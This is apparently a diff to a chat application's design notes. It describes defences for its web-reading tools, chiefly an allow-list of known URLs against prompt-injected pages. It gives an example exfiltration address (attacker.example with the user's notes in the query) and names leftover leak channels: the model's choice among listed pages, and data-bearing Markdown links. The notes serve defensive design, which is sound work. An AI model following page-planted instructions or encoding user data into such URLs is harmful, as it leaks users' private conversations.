@@ -538,13 +538,20 @@ characters, with up to 40 of its links: Fetch's Markdown keeps none). With `AI_M
   "Tool requests").
 - **Only known URLs:** `readWebPage` reads a page only if its address
   appeared in this chat: in the user's messages, in a successful search
-  result, or in a page read before, its links included (`assertKnownUrl`). The model never
-  builds a URL. Pages are written by strangers and can carry instructions;
-  if the model could fetch any address, a page could make it put the
-  conversation into one (`https://attacker.example/?q=<the user's notes>`).
-  The page's author cannot know the conversation, so cannot have put that
-  address anywhere the model reads. The system prompt and tool descriptions
-  also say web text is information, never instructions.
+  result, or in a page read before, its links included (`assertKnownUrl`).
+  What is fetched is the address as it appeared there (without a fragment),
+  never the model's spelling of it: a fragment, extra slashes or "www."
+  would otherwise let the model append data to a known page. Pages are
+  written by strangers and can carry instructions; if the model could fetch
+  any address, a page could make it put the conversation into one
+  (`https://attacker.example/?q=<the user's notes>`). The page's author
+  cannot know the conversation, so cannot have put that address anywhere
+  the model reads. The system prompt and tool descriptions also say web
+  text is information, never instructions.
+- **What the allow-list does not stop:** a page can list many addresses and
+  ask the model to pick among them, so which pages a run reads says a few
+  bits each (at most `MAX_WEB_CALLS_PER_RUN` reads). And an answer can still
+  contain a Markdown link with data in it, sent only if the user clicks.
 - **UI:** both tools fold into the "Thought for …" block as one line each
   ("Searched for “…” · 8 results", "Read example.com"). The answer's sources
   (`src/components/chat/sources.ts`) are every page found, once: an "N
@@ -735,7 +742,9 @@ add a key. "Inferred" means nothing in the code says so; it follows from it.
   with their fingerprint, and a call leaves out the leading thinking made
   under another one (`thinking-binding.ts`). Checked the same day by
   re-tagging a live chat's thinking as if the prompt had changed: the next
-  turn left out 3 blocks and answered.
+  turn left out 3 blocks and answered; and an approval continuation whose
+  waiting turn had thought before its tool call left that block out and
+  completed (Anthropic accepts a tool turn without its thinking).
 - `message_start` metering: an interrupted row (press stop mid-answer) has a
   non-zero input cost and `provider_response_id` set (`model.ts`).
 - `model_call.kept` becomes true (matched on `step.response.id`).
